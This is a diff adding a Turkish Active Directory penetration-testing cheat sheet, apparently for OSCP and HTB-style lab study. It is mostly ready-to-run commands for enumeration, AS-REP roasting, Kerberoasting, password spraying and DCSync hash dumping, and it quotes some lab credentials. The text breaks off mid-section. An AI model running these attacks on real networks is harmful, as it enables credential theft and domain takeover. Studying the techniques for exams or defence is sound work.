+| DCSync | DC'den replication ile hash çekme | `secretsdump.py`, mimikatz `lsadump::dcsync` |
+
+## Tipik PG/HTB AD akışı
+```text
+null SMB/LDAP  ->  user listesi (RID brute / ldapsearch / kerbrute)
+              ->  AS-REP roast + password spray
+              ->  ilk geçerli cred  ->  BloodHound
+              ->  Kerberoast / ACL abuse  ->  ikinci user
+              ->  evil-winrm shell  ->  yerel privesc (SeImpersonate/SeBackup)
+              ->  RBCD / silver ticket / GPO  ->  Domain Admin
+              ->  DCSync (secretsdump)  ->  Administrator hash  ->  evil-winrm -H
+```
+
+## Karar tablosu — elimde ne var → sonraki adım
+| Elimde olan | Ne yapacağım |
+|---|---|
+| Hiçbir şey (sadece IP) | null SMB/LDAP, RID brute, `kerbrute userenum` (bkz. ad-enum-nocreds) |
+| Kullanıcı listesi (parola yok) | AS-REP roast (`GetNPUsers -no-pass`), password spray (bkz. ad-asrep / ad-spray) |
+| Bir kullanıcı:parola | BloodHound + Kerberoast + cred validate (bkz. ad-enum-creds / ad-kerberoast) |
+| NTLM hash (parola yok) | pass-the-hash: `evil-winrm -H`, `psexec -hashes`, secretsdump |
+| GenericWrite/GenericAll bir nesnede | ACL abuse: targeted kerberoast / shadow creds / parola sıfırla (ad2: ad-acl-abuse) |
+| GenericAll bir computer'da | RBCD attack (ad2: ad-rbcd) |
+| SeImpersonate açık servis hesabı | PrintSpoofer / GodPotato → SYSTEM (Senaryo 1) |
+| ntds.dit + SYSTEM hive | offline `secretsdump.py -system -ntds LOCAL` |
+| Domain Admin / DA-equiv | DCSync (ad2: ad-dump-dcsync) → tüm domain |
+
+## İlk olarak yapılması gereken hijyen
+**1) /etc/hosts'a DC ve domain ekle** (Kerberos isim ister, IP yetmez):
+```bash
+echo "10.10.10.10  DC01.access.offsec access.offsec DC01" | sudo tee -a /etc/hosts
+```
+**2) Clock skew'i düzelt** (Kerberos `KRB_AP_ERR_SKEW` hatası en sık tuzaktır — DC saatiyle senkron ol):
+```bash
+sudo ntpdate 10.10.10.10        # ya da: sudo rdate -n 10.10.10.10
+# ntpdate yoksa:
+sudo timedatectl set-ntp off && sudo ntpdate -u 10.10.10.10
+# tek seferlik, sistem saatini bozmadan:
+faketime "$(ntpdate -q 10.10.10.10 | sed -n 's/.*server.*offset \(.*\) sec/now/p')" impacket-getST ...
+```
+> warn: `KRB_AP_ERR_SKEW(Clock skew too great)` görürsen panik yapma — saatini DC'ye senkronla (`sudo ntpdate DC_IP`) ve komutu tekrar dene. Impacket Kerberos araçları (`-k`) bunu çok takar.
+
+> tip: Domain adını her zaman tam yaz: `DOMAIN/user:pass` (impacket) ve `DC.domain.local` (Kerberos SPN/host). `nslookup` yerine `/etc/hosts` kullan; DNS DC'nin kendisidir.
+
+> win: Hedef her zaman aynı: **Domain Admin** ya da **DC üzerinde SYSTEM**. Oraya varınca DCSync ile Administrator NT hash'ini al, `evil-winrm -i DC -u administrator -H <hash>` ile gir ve flag'i oku.
+</script>
+
+<script type="text/markdown" data-id="ad-enum-nocreds" data-group="ad" data-title="AD Enumeration — Kimlik Bilgisiz (null SMB/LDAP, RID)" data-difficulty="Ref" data-tags="enum4linux, ldapsearch, anonymous, null session, rid cycling, rpcclient, kerbrute, userenum, smbclient, crackmapexec, hutch, resourced" data-summary="Anonim SMB/LDAP, RID brute, kerbrute ile kullanıcı/parola toplama (Hutch, Resourced).">
+> info: **Ne zaman?** Elinde sadece bir IP var, **hiçbir kimlik bilgisi yok**. Amaç: kullanıcı listesi çıkarmak, anonim okunabilir share/LDAP bulmak, hatta `description` alanında parola yakalamak. Bu adım AS-REP roast ve password spray için yakıt üretir.
+
+## Adım 0 — Domain ve DC'yi tespit et
+```bash
+nmap -p 88,135,139,389,445,464,636,3268,5985 -sV 10.10.10.10
+# 88 (Kerberos) + 389 (LDAP) açıksa burası bir DC.
+crackmapexec smb 10.10.10.10            # domain adı, hostname, OS, SMB signing
+nxc smb 10.10.10.10                     # netexec ayni isi yapar
+```
+Çıktıdan **domain (FQDN)** ve **hostname**'i al, /etc/hosts'a ekle:
+```bash
+echo "10.10.10.10  DC01.DOMAIN.LOCAL DOMAIN.LOCAL DC01" | sudo tee -a /etc/hosts
+```
+
+## Adım 1 — Null SMB session (paylaşım + kullanıcı)
+```bash
+smbclient -N -L //10.10.10.10                     # anonim share listele
+smbmap -H 10.10.10.10 -u '' -p ''                 # erisim seviyeleriyle
+crackmapexec smb 10.10.10.10 -u '' -p '' --shares
+crackmapexec smb 10.10.10.10 -u '' -p '' --users  # null ile user listesi
+crackmapexec smb 10.10.10.10 -u 'guest' -p '' --shares   # guest da dene
+```
+Okunabilir share bulduysan içine gir (Vault tarzı writable `DocumentsShare`):
+```bash
+smbclient -N //10.10.10.10/DocumentsShare
+# smbclient icinde: ls, get dosya, put dosya (writable ise NTLM theft icin .lnk birak)
+```
+
+## Adım 2 — RID cycling (anonim user enumeration)
+SMB `--users` boş dönerse RID brute ile SID'leri tarayıp kullanıcı çıkar:
+```bash
+crackmapexec smb 10.10.10.10 -u '' -p '' --rid-brute
+crackmapexec smb 10.10.10.10 -u 'guest' -p '' --rid-brute 4000
+nxc smb 10.10.10.10 -u '' -p '' --rid-brute
+# rpcclient ile manuel RID cycling:
+rpcclient -U "" -N 10.10.10.10
+```
+`rpcclient` içinde:
+```text
+enumdomusers
+enumdomgroups
+querydispinfo
+queryuser 0x456
+lookupnames administrator
+lookupsids S-1-5-21-...-500
+```
+Çıkan kullanıcıları temizleyip listeye yaz:
+```bash
+crackmapexec smb 10.10.10.10 -u '' -p '' --rid-brute | grep SidTypeUser | awk -F'\\\\' '{print $2}' | awk '{print $1}' > users.txt
+```
+
+## Adım 3 — enum4linux-ng (hepsini birden)
+```bash
+enum4linux-ng -A 10.10.10.10
+enum4linux-ng -A -u '' -p '' 10.10.10.10
+enum4linux 10.10.10.10            # eski surum, hala ise yarar
+```
+
+## Adım 4 — Anonymous LDAP (HUTCH örneği — description'da parola)
+LDAP anonim bind sıkça açıktır. Tüm dizini çek, **`description` alanında düz metin parola** ara:
+```bash
+# base DN'i ogren:
+ldapsearch -x -H ldap://10.10.10.10 -s base namingcontexts
+# tum nesneleri dump et:
+ldapsearch -x -H ldap://10.10.10.10 -b "DC=hutch,DC=offsec"
+# sadece kullanici + description (parola burada cikar):
+ldapsearch -x -H ldap://10.10.10.10 -b "DC=hutch,DC=offsec" "(objectClass=user)" sAMAccountName description
+# description iceren her seyi grep'le:
+ldapsearch -x -H ldap://10.10.10.10 -b "DC=hutch,DC=offsec" | grep -i descr
+```
+> win: **Hutch örneği:** `ldapsearch` çıktısında `fmcsorley` kullanıcısının `description` alanında düz metin parola `CrabSharkJellyfish192` çıkar. Bu cred ile WebDAV (IIS) üzerinden ASPX shell yüklenir → foothold.
+
+windapsearch / nmap ile de aynı:
+```bash
+windapsearch.py --dc-ip 10.10.10.10 -u "" --full
+nmap -p 389 --script ldap-search,ldap-rootdse 10.10.10.10
+```
+
+## Adım 5 — kerbrute userenum (geçerli kullanıcıları doğrula)
+Kerberos pre-auth, var olmayan kullanıcı için farklı hata döner → geçerli kullanıcıları sessizce tespit eder (kilitlenme yok):
+```bash
+kerbrute userenum --dc 10.10.10.10 -d DOMAIN.LOCAL users.txt
+kerbrute userenum --dc 10.10.10.10 -d DOMAIN.LOCAL /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt
+```
+> tip: `kerbrute` bazı kullanıcıları `[+] VALID USERNAME` derken **`has no pre auth`** de söyleyebilir — bu **AS-REP roast** adayıdır, hemen GetNPUsers'a geç (bkz. ad-asrep).
+
+## Adım 6 — RESOURCED akışı (null → RID → description password)
+```bash
+# 1) user listesi ve description'lari cek:
+nxc smb 10.10.11.50 -u '' -p '' --users
+crackmapexec smb 10.10.11.50 -u '' -p '' --rid-brute
+# 2) description alaninda parola: V.Ventz:HotelCalifornia194
+nxc smb 10.10.11.50 -u 'V.Ventz' -p 'HotelCalifornia194' --shares
+# 3) "Password Audit" share'inde offline AD veritabani (ntds.dit, SYSTEM, SECURITY) var
+smbclient //10.10.11.50/'Password Audit' -U 'V.Ventz%HotelCalifornia194'
+# get ntds.dit, get SYSTEM, get SECURITY  ->  sonra offline secretsdump (bkz. ad-dump-dcsync)
+```
+
+## nmap AD scriptleri (toplu recon)
+```bash
+nmap -p 88 --script krb5-enum-users --script-args krb5-enum-users.realm='DOMAIN.LOCAL',userdb=users.txt 10.10.10.10
+nmap -p 389,636,3268 --script "ldap* and not brute" 10.10.10.10
+nmap -p 445 --script smb-enum-shares,smb-enum-users,smb-os-discovery 10.10.10.10
+```
+
+## Sorun Giderme
+- `smbclient -N -L` "NT_STATUS_ACCESS_DENIED" → null kapalı; `guest` dene, sonra RID brute.
+- `ldapsearch` "Operations error 000004DC" → anonim bind kapalı; cred bulunca tekrar dene.
+- RID brute boş dönüyor → `--rid-brute 10000` ile aralığı genişlet.
+- `kerbrute` "Errored on... " → /etc/hosts'ta DC FQDN yok ya da clock skew var.
+</script>
+
+<script type="text/markdown" data-id="ad-enum-creds" data-group="ad" data-title="AD Enumeration — Kimlik Bilgili & BloodHound" data-difficulty="Ref" data-tags="bloodhound, sharphound, bloodhound-python, crackmapexec, netexec, ldapdomaindump, smbmap, getadusers, spn, shares, neo4j" data-summary="Geçerli creds ile: BloodHound toplama, share/SPN/user envanteri, saldırı yolu bulma.">
+> info: **Ne zaman?** Elinde **en az bir geçerli `kullanıcı:parola` ya da NT hash** var. Amaç: tüm domain'i haritalamak, BloodHound ile Domain Admin'e giden en kısa yolu bulmak, share/SPN/grup envanterini çıkarmak.
+
+## Adım 1 — Cred'i doğrula (her serviste)
+```bash
+crackmapexec smb 10.10.10.10 -u KULLANICI -p 'PAROLA'           # (Pwn3d! = admin)
+crackmapexec smb 10.10.10.10 -u KULLANICI -H NTHASH             # pass-the-hash
+crackmapexec winrm 10.10.10.10 -u KULLANICI -p 'PAROLA'         # winrm erisimi var mi
+crackmapexec ldap 10.10.10.10 -u KULLANICI -p 'PAROLA'
+nxc smb 10.10.10.10 -u KULLANICI -p 'PAROLA' --shares
+```
+> tip: `crackmapexec smb ... ` çıktısında **(Pwn3d!)** görürsen o host'ta zaten lokal adminsin — `psexec`/`wmiexec`/`evil-winrm` ile direkt SYSTEM shell al.
+
+## Adım 2 — Kullanıcı / grup / parola politikası
+```bash
+crackmapexec smb 10.10.10.10 -u KULLANICI -p 'PAROLA' --users
+crackmapexec smb 10.10.10.10 -u KULLANICI -p 'PAROLA' --groups
+crackmapexec smb 10.10.10.10 -u KULLANICI -p 'PAROLA' --pass-pol      # lockout/spray icin sart
+crackmapexec smb 10.10.10.10 -u KULLANICI -p 'PAROLA' --loggedon-users
+GetADUsers.py -all DOMAIN.LOCAL/KULLANICI:'PAROLA' -dc-ip 10.10.10.10
+impacket-GetADUsers -all DOMAIN.LOCAL/KULLANICI:'PAROLA' -dc-ip 10.10.10.10
+```
+
+## Adım 3 — Share avlama (parola/dosya için)
+```bash
+crackmapexec smb 10.10.10.10 -u KULLANICI -p 'PAROLA' --shares
+smbmap -H 10.10.10.10 -u KULLANICI -p 'PAROLA' -R          # recursive listele
+smbmap -H 10.10.10.10 -u KULLANICI -p 'PAROLA' -R SHARENAME --depth 5
+# icerikte parola/cred avla (manspider):
+manspider 10.10.10.10 -u KULLANICI -p 'PAROLA' -c password passw cred -e txt xml ini config ps1
+# SYSVOL / NETLOGON'da GPP cpassword + scriptler:
+crackmapexec smb 10.10.10.10 -u KULLANICI -p 'PAROLA' -M gpp_password
+crackmapexec smb 10.10.10.10 -u KULLANICI -p 'PAROLA' -M gpp_autologin
+```
+
+## Adım 4 — ldapdomaindump (komple LDAP dump → HTML)
+```bash
+ldapdomaindump -u 'DOMAIN.LOCAL\KULLANICI' -p 'PAROLA' 10.10.10.10 -o ldapdump/
+# domain_users.html, domain_computers.html, domain_groups.html olusur
+ldapsearch -x -H ldap://10.10.10.10 -D 'KULLANICI@DOMAIN.LOCAL' -w 'PAROLA' -b "DC=DOMAIN,DC=LOCAL"
+```
+
+## Adım 5 — BloodHound collection (en kritik)
+**Kali'den (Python collector, hedefe dosya atmadan):**
+```bash
+bloodhound-python -u KULLANICI -p 'PAROLA' -d DOMAIN.LOCAL -ns 10.10.10.10 -c all --zip
+# hash ile:
+bloodhound-python -u KULLANICI --hashes :NTHASH -d DOMAIN.LOCAL -ns 10.10.10.10 -c all --zip
+# DNS sorun cikarirsa:
+bloodhound-python -u KULLANICI -p 'PAROLA' -d DOMAIN.LOCAL -dc DC01.DOMAIN.LOCAL -ns 10.10.10.10 -c All,LoggedOn --zip
+```
+**Hedef Windows üzerinden (SharpHound):**
+```powershell
+# exe:
+.\SharpHound.exe -c All --zipfilename loot
+# ps1:
+Import-Module .\SharpHound.ps1
+Invoke-BloodHound -CollectionMethod All -ZipFileName loot.zip
+```
+**crackmapexec ile (LDAP bloodhound modülü):**
+```bash
+crackmapexec ldap 10.10.10.10 -u KULLANICI -p 'PAROLA' --bloodhound -c all --dns-server 10.10.10.10
+```
+
+## Adım 6 — neo4j + BloodHound GUI
+```bash
+sudo neo4j start                  # http://localhost:7474  (ilk giris neo4j/neo4j)
+bloodhound &                      # GUI ac, .zip'leri surukle-birak (Upload Data)
+```
+GUI'de yapılacaklar:
+1. Sahip olduğun kullanıcıya sağ tık → **Mark User as Owned**.
+2. Sol panel → **Shortest Paths to Domain Admins**.
+3. Pathfinding: owned user → "Domain Admins" grubu.
+4. Node Info → **Outbound Object Control** (GenericAll/GenericWrite/WriteDACL hedeflerini gör).
+5. Hazır sorgular: "Find Kerberoastable Accounts", "Find AS-REP Roastable Users", "Shortest Paths from Owned Principals".
+
+## Pratik BloodHound bulguları → eylem
+| BloodHound kenarı | Ne yap | Detay bloğu |
+|---|---|---|
+| MemberOf (zayıf grup) | grup yetkisini kullan | ad2: ad-acl-abuse |
+| GenericWrite (user) | targeted kerberoast / shadow creds | ad-kerberoast / ad2 |
+| GenericAll (user) | parola sıfırla (`net rpc`) | ad2: ad-acl-abuse |
+| GenericAll (computer) | RBCD attack | ad2: ad-rbcd |
+| ReadGMSAPassword | gMSA NT hash oku | ad2 / Heist |
+| WriteDacl (domain) | DCSync hakkı ver | ad2: ad-dump-dcsync |
+| GenericWrite (GPO) | SharpGPOAbuse | ad2: ad-acl-abuse / Vault |
+
+> win: BloodHound "Shortest Path to Domain Admins" tek tıkla foothold'undan DA'ya giden zinciri çizer. PG/HTB AD kutularının çoğu bu grafikte **2-3 kenarlık** bir yoldur — sırayla her kenarı istismar et.
+
+## Sorun Giderme
+- `bloodhound-python` "DNS lookup failed" → `-ns DC_IP` ve `-dc DC_FQDN` ver, /etc/hosts'u kontrol et.
+- neo4j açılmıyor → `sudo neo4j console` ile hatayı gör; port 7687/7474 çakışması olabilir.
+- Boş graf → yanlış .zip yüklendin ya da collection `-c all` değildi; tekrar topla.
+</script>
+
+<script type="text/markdown" data-id="ad-asrep" data-group="ad" data-title="AS-REP Roasting" data-difficulty="Ref" data-tags="asrep, asreproast, getnpusers, impacket, rubeus, hashcat, 18200, kerberos preauth, dont require preauth" data-summary="Pre-auth kapalı kullanıcıların hash'ini al, kır (hashcat 18200).">
+> info: **Ne zaman?** Bir kullanıcıda **"Do not require Kerberos preauthentication"** (`DONT_REQ_PREAUTH`) bayrağı açıksa, DC bu kullanıcı için **parola gerektirmeden** şifreli bir AS-REP döner. Bu yanıtı offline kırarsın. **Parola/cred GEREKTİRMEZ** — sadece kullanıcı adı listesi yeter. İlk foothold için altın madeni.
+
+## Adım 1 — Hedefi tespit et
+BloodHound: "Find AS-REP Roastable Users". Ya da `--users` ile bayrağı kontrol et:
+```bash
+crackmapexec ldap 10.10.10.10 -u '' -p '' --asreproast asrep.txt
+crackmapexec ldap 10.10.10.10 -u KULLANICI -p 'PAROLA' --asreproast asrep.txt
+```
+
+## Adım 2 — GetNPUsers.py (cred YOK senaryosu)
+Elinde sadece kullanıcı listesi varsa:
+```bash
+impacket-GetNPUsers DOMAIN.LOCAL/ -usersfile users.txt -no-pass -dc-ip 10.10.10.10 -format hashcat -outputfile asrep.txt
+# tek kullanici:
+impacket-GetNPUsers DOMAIN.LOCAL/ -no-pass -dc-ip 10.10.10.10 KULLANICI
+# eski cagrim:
+GetNPUsers.py DOMAIN.LOCAL/ -usersfile users.txt -no-pass -dc-ip 10.10.10.10
+```
+Cred VARSA (tüm roastable hesapları otomatik bul):
+```bash
+impacket-GetNPUsers DOMAIN.LOCAL/KULLANICI:'PAROLA' -request -dc-ip 10.10.10.10 -format hashcat -outputfile asrep.txt
+```
+Çıktı şu formatta olur:
+```text
+$krb5asrep$23$user@DOMAIN.LOCAL:abcd1234...$ef56...
+```
+
+## Adım 3 — hashcat ile kır (mode 18200)
+```bash
+hashcat -m 18200 asrep.txt /usr/share/wordlists/rockyou.txt
+hashcat -m 18200 asrep.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule
+# john alternatifi:
+john --wordlist=/usr/share/wordlists/rockyou.txt asrep.txt
+hashcat -m 18200 asrep.txt --show     # kirilani goster
+```
+
+## Adım 4 — Rubeus (hedef Windows üzerindeysen)
+```powershell
+.\Rubeus.exe asreproast /format:hashcat /outfile:asrep.txt
+.\Rubeus.exe asreproast /nowrap
+```
+
+## Adım 5 — Bulunan parola → spray / login
+```bash
+# parolayi her serviste dogrula:
+crackmapexec smb 10.10.10.10 -u KULLANICI -p 'KIRILAN_PAROLA' --shares
+crackmapexec winrm 10.10.10.10 -u KULLANICI -p 'KIRILAN_PAROLA'
+evil-winrm -i 10.10.10.10 -u KULLANICI -p 'KIRILAN_PAROLA'
+# ayni parolayi tum kullanicilara dene (reuse cok yaygin):
+crackmapexec smb 10.10.10.10 -u users.txt -p 'KIRILAN_PAROLA' --continue-on-success
+```
+
+> win: AS-REP roast + zayıf parola, cred'siz başlanan bir AD kutusunda **tek hamlede foothold** demektir. Kırılan parolayı önce spray et — aynı parola başka hesaplarda da çalışabilir.
+
+## Sorun Giderme
+- `GetNPUsers` boş dönüyor → kimse `DONT_REQ_PREAUTH` değil; password spray / Kerberoast'a geç.
+- "KDC_ERR_C_PRINCIPAL_UNKNOWN" → kullanıcı adı yanlış/yok; user listeni `kerbrute`la doğrula.
+- "Clock skew too great" → `sudo ntpdate 10.10.10.10`.
+- hashcat kırmıyor → daha büyük wordlist + rule (`best64`, `rockyou-30000`) dene.
+</script>
+
+<script type="text/markdown" data-id="ad-kerberoast" data-group="ad" data-title="Kerberoasting" data-difficulty="Ref" data-tags="kerberoast, getuserspns, impacket, rubeus, hashcat, 13100, spn, service account, tgs" data-summary="SPN'li servis hesaplarının TGS hash'ini al, kır (hashcat 13100).">
+> info: **Ne zaman?** Bir kullanıcı hesabında **SPN (ServicePrincipalName)** tanımlıysa (genellikle servis hesapları: MSSQLSvc, HTTP, CIFS...), herhangi bir authenticated kullanıcı bu servise ait **TGS bileti** isteyebilir. Bilet hesabın NT hash'iyle şifrelidir → offline kırılır. **Geçerli bir domain cred gerektirir** (AS-REP'in aksine).
+
+## Adım 1 — SPN'li hesapları bul
+BloodHound: "Find Kerberoastable Accounts". Ya da direkt iste:
+```bash
+# sadece listele (-request olmadan):
+impacket-GetUserSPNs DOMAIN.LOCAL/KULLANICI:'PAROLA' -dc-ip 10.10.10.10
+crackmapexec ldap 10.10.10.10 -u KULLANICI -p 'PAROLA' --kerberoasting kerb.txt
+```
+
+## Adım 2 — GetUserSPNs.py ile bileti çek
+```bash
+impacket-GetUserSPNs DOMAIN.LOCAL/KULLANICI:'PAROLA' -dc-ip 10.10.10.10 -request -outputfile kerb.txt
+# tek hesabi hedefle:
+impacket-GetUserSPNs DOMAIN.LOCAL/KULLANICI:'PAROLA' -dc-ip 10.10.10.10 -request-user svc_mssql -outputfile kerb.txt
+# hash ile:
+impacket-GetUserSPNs DOMAIN.LOCAL/KULLANICI -hashes :NTHASH -dc-ip 10.10.10.10 -request
+# eski cagrim:
+GetUserSPNs.py DOMAIN.LOCAL/KULLANICI:'PAROLA' -dc-ip 10.10.10.10 -request
+```
+Çıktı:
+```text
+$krb5tgs$23$*svc_mssql$DOMAIN.LOCAL$MSSQLSvc/DC.domain.local*$a1b2...$c3d4...
+```
+
+## Adım 3 — hashcat ile kır (mode 13100)
+```bash
+hashcat -m 13100 kerb.txt /usr/share/wordlists/rockyou.txt
+hashcat -m 13100 kerb.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule
+hashcat -m 13100 kerb.txt --show
+# john:
+john --wordlist=/usr/share/wordlists/rockyou.txt kerb.txt
+```
+
+## Adım 4 — Rubeus (hedef Windows üzerindeysen)
+```powershell
+.\Rubeus.exe kerberoast /outfile:kerb.txt /nowrap
+.\Rubeus.exe kerberoast /user:svc_mssql /outfile:kerb.txt
+# stats (hangi hesaplar roastable):
+.\Rubeus.exe kerberoast /stats
+```
+
+## Adım 5 — Targeted Kerberoasting (GenericWrite ile SPN ekleme)
+BloodHound'da bir kullanıcı üzerinde **GenericWrite/GenericAll** varsa, hedefe geçici SPN yazıp kerberoast edebilirsin:
+```bash
+# powerview.py / targetedKerberoast.py ile tek komutta:
+python3 targetedKerberoast.py -v -d DOMAIN.LOCAL -u KULLANICI -p 'PAROLA' --request-user HEDEF_USER
+# manuel (impacket addspn / bloodyAD):
+bloodyAD -u KULLANICI -p 'PAROLA' -d DOMAIN.LOCAL --host DC01.DOMAIN.LOCAL set object HEDEF_USER servicePrincipalName -v "fake/svc1"
+impacket-GetUserSPNs DOMAIN.LOCAL/KULLANICI:'PAROLA' -request-user HEDEF_USER -dc-ip 10.10.10.10
+# is bitince SPN'i temizle.
+```
+PowerView (Windows):
+```powershell
+Set-DomainObject -Identity HEDEF_USER -Set @{serviceprincipalname='fake/svc1'}
+Get-DomainSPNTicket -SPN 'fake/svc1' | fl
+```
+
+## Adım 6 — Kırılan parola → kullan / spray
+```bash
+crackmapexec smb 10.10.10.10 -u svc_mssql -p 'KIRILAN_PAROLA' --shares
+evil-winrm -i 10.10.10.10 -u svc_mssql -p 'KIRILAN_PAROLA'
+crackmapexec smb 10.10.10.10 -u users.txt -p 'KIRILAN_PAROLA' --continue-on-success
+```
+
+> win: **Access örneği:** `Invoke-Kerberoast.ps1` / `GetUserSPNs` ile `MSSQLSvc/DC.access.offsec` bileti alınır, `john` ile `svc_mssql:trustno1` kırılır → bu hesap `SeManageVolumePrivilege` taşır → SYSTEM. Kerberoast çoğu AD kutusunun ikinci halkasıdır.
+
+> warn: Kerberoast Kerberos kullanır → **clock skew**'e çok hassas. "KRB_AP_ERR_SKEW" görürsen `sudo ntpdate 10.10.10.10` ile saatini DC'ye senkronla ve tekrar dene.
+
+## Sorun Giderme
+- `GetUserSPNs` "No entries found" → SPN'li user yok; makine hesapları (computer$) roast edilmez/genelde kırılmaz.
+- Bilet alındı ama kırılmıyor → servis hesabı güçlü parolalıdır (özellikle gMSA/managed → kırılamaz). gMSA için ReadGMSAPassword yolunu dene (ad2/Heist).
+- "Clock skew too great" → saat senkronu.
+</script>
+
+<script type="text/markdown" data-id="ad-spray" data-group="ad" data-title="Password Spraying & Şifre Tekrarı" data-difficulty="Ref" data-tags="password spray, kerbrute, crackmapexec, netexec, lockout, pass policy, reuse, smb, winrm" data-summary="Tek parolayı tüm kullanıcılara dene; bulunan parolayı her serviste tekrar dene.">
+> info: **Ne zaman?** Bir kullanıcı listen var ve ya hiç parolan yok (tek bir tahmini deneyeceksin) ya da bir parola buldun ve **aynısını tüm kullanıcılarda** denemek istiyorsun. **Spray = tek parola × çok kullanıcı** (kilitlenmeyi önler). Brute force'un (tek user × çok parola) aksine, spray güvenlidir çünkü her hesaba sadece 1 deneme gider.
+
+## Adım 0 — ÖNCE parola politikasını oku (lockout!)
+```bash
+crackmapexec smb 10.10.10.10 -u KULLANICI -p 'PAROLA' --pass-pol
+# cred yoksa null ile dene:
+crackmapexec smb 10.10.10.10 -u '' -p '' --pass-pol
+enum4linux-ng -A 10.10.10.10 | grep -iA5 lockout
+rpcclient -U "" -N 10.10.10.10 -c "getdompwinfo"
+```
+> warn: **LOCKOUT TUZAĞI!** Politikada `Account Lockout Threshold: 5` görürsen, her kullanıcıya **en fazla 3 deneme** yap ve denemeler arası bekle. Threshold `0` (Never) ise rahatça spray edebilirsin. Sınavda bir hesabı kilitlersen o vektörü kaybedebilirsin — önce politikayı oku!
+
+## Adım 1 — kerbrute ile spray (en sessiz, en hızlı)
+```bash
+kerbrute passwordspray --dc 10.10.10.10 -d DOMAIN.LOCAL users.txt 'Welcome1'
+kerbrute passwordspray --dc 10.10.10.10 -d DOMAIN.LOCAL users.txt 'Spring2023'
+# kullanici=parola varyasyonu:
+kerbrute bruteuser --dc 10.10.10.10 -d DOMAIN.LOCAL passwords.txt KULLANICI
+```
+
+## Adım 2 — crackmapexec / netexec ile spray
+```bash
+# tek parola, tum kullanicilar (basariyi bulunca durma):
+crackmapexec smb 10.10.10.10 -u users.txt -p 'Spring2023' --continue-on-success
+nxc smb 10.10.10.10 -u users.txt -p 'Welcome1' --continue-on-success
+# username == password dene (cok yaygin: info:info):
+crackmapexec smb 10.10.10.10 -u users.txt -p users.txt --no-bruteforce --continue-on-success
+# birden fazla parola (DIKKAT: lockout!):
+crackmapexec smb 10.10.10.10 -u users.txt -p passwords.txt --continue-on-success
+```
+
+## Adım 3 — Bulunan cred'i HER serviste dene
+```bash
+# (Pwn3d! = lokal admin)
+crackmapexec smb 10.10.10.10 -u BULUNAN_USER -p 'BULUNAN_PAROLA' --shares
+crackmapexec winrm 10.10.10.10 -u BULUNAN_USER -p 'BULUNAN_PAROLA'
+crackmapexec mssql 10.10.10.10 -u BULUNAN_USER -p 'BULUNAN_PAROLA'
+crackmapexec rdp 10.10.10.10 -u BULUNAN_USER -p 'BULUNAN_PAROLA'
+evil-winrm -i 10.10.10.10 -u BULUNAN_USER -p 'BULUNAN_PAROLA'
+xfreerdp /v:10.10.10.10 /u:BULUNAN_USER /p:'BULUNAN_PAROLA' +clipboard
+```
+
+## Adım 4 — Şifre tekrarı (reuse) — bulduğun parolayı yay
+Bir hesabın parolasını öğrendin mi? **Aynısını tüm kullanıcılarda** dene (lateral movement'in en ucuz yolu):
+```bash
+crackmapexec smb 10.10.10.10 -u users.txt -p 'KIRILAN_PAROLA' --continue-on-success
+# birden fazla host'a karsi:
+crackmapexec smb 10.10.10.0/24 -u BULUNAN_USER -p 'BULUNAN_PAROLA'
+```
+
+## Yaygın parola desenleri (sınavda dene)
+| Desen | Örnek | Not |
+|---|---|---|
+| Mevsim + Yıl | `Spring2023`, `Summer2024!` | **Nagoya: Craig.Carr:Spring2023** |
+| Şirket + sayı | `Company123`, `Welcome1` | helpdesk reset'leri |
+| Klasikler | `Password1`, `P@ssw0rd`, `Changeme123` | |
+| username=password | `info:info` | **Hokkaido: info:info** |
+| Coğrafya | `HotelCalifornia194`, `enox:california` | desc/SSRF kaynaklı |
+
+> win: **Nagoya:** `crackmapexec smb -u users.txt -p Spring2023` → `Craig.Carr:Spring2023` bulunur. **Hokkaido:** username=password spray ile `info:info` yakalanır → ilk foothold. Mevsim+yıl ve user=pass desenlerini her zaman dene.
+
+## Sorun Giderme
+- Hiç hit yok → desenleri ve `--no-bruteforce` (user=pass) modunu dene; user listeni `kerbrute userenum` ile doğrula.
+- "STATUS_ACCOUNT_LOCKED_OUT" → birini kilitledin; bekle (lockout duration), bir daha çok parola sprayleme.
+- "STATUS_PASSWORD_MUST_CHANGE" → cred doğru ama parola değiştirilmeli; `rpcclient`/`smbpasswd` ya da impacket `changepasswd.py` ile yeni parola set et, sonra gir.
+- `winrm` reddediyor ama `smb` çalışıyor → kullanıcı "Remote Management Users" grubunda değil; başka vektör (psexec/rdp) dene.
+</script>
+
+<script type="text/markdown" data-id="ad-dump-dcsync" data-group="ad" data-title="Hash Dump & DCSync (secretsdump, NTDS)" data-difficulty="Ref" data-tags="secretsdump, dcsync, ntds, mimikatz, lsadump, sam, lsa, pass the hash, krbtgt, impacket" data-summary="SAM/LSA/NTDS dump ve DCSync ile tüm domain hash'leri (krbtgt dahil).">
+> info: **Ne zaman?** Bir hesabın parolası/hash'i elinde ve hedefte **admin** (yerel veya domain) yetkin var, ya da **Replication** (DCSync) hakkın var. Amaç: makinenin tüm hash'lerini (yerel SAM) veya **tüm domain hash'lerini** (NTDS.dit) dump etmek. En kıymetlisi `krbtgt` hash'i — golden ticket'a açılır.
+
+## Adım 1 — Uzaktan tek komutla dump (admin gerek)
+Yerel admin hash'lerini (SAM) + LSA secrets + cached domain creds çeker:
+```bash
+impacket-secretsdump DOMAIN/KULLANICI:PAROLA@HEDEF
+```
+Pass-the-Hash ile (parola yerine NT hash):
+```bash
+impacket-secretsdump -hashes :NTHASH DOMAIN/KULLANICI@HEDEF
+```
+Sadece yerel makine (workgroup):
+```bash
+impacket-secretsdump ./Administrator:PAROLA@HEDEF
+```
+> note: Çıktı 3 bölüm: `[*] Dumping local SAM hashes`, `[*] Dumping cached domain logon` (DCC2, john -m 2100), `[*] Dumping LSA Secrets` (servis hesabı plaintext parolaları burada çıkar!).
+
+## Adım 2 — DCSync: tüm domain hash'lerini çek (DC'ye git)
+`-just-dc` NTDS.dit'in tamamını (NT + Kerberos keys) replikasyonla çeker. Domain Admin veya **Replicating Directory Changes** hakkı gerekir:
+```bash
+impacket-secretsdump -just-dc DOMAIN/KULLANICI:PAROLA@DC
+impacket-secretsdump -just-dc-ntlm DOMAIN/KULLANICI:PAROLA@DC
+```
+Sadece tek kullanıcı (gürültüyü azalt, ör. krbtgt):
+```bash
+impacket-secretsdump -just-dc-user krbtgt DOMAIN/KULLANICI:PAROLA@DC
